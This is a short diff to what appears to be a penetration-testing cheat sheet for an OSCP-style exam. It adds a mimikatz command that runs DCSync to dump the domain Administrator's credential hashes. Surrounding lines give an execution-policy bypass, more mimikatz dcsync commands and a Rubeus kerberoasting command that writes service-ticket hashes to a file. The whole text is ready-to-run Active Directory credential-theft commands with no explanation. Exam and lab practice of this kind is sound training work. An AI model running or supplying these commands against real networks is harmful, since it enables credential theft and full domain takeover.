@@ -620,6 +620,7 @@ powershell -ep bypass
 /// dcsync
 mimikatz # lsadump::dcsync /user:corp\Administrator
 mimikatz # lsadump::dcsync /user:corp\<username>
+.\mimikatz.exe "privilege::debug" "lsadump::dcsync /domain:oscp.exam /user:Administrator" "exit"
 
 /// Kerberoasting
 .\Rubeus.exe kerberoast /outfile:hashes.kerberoast
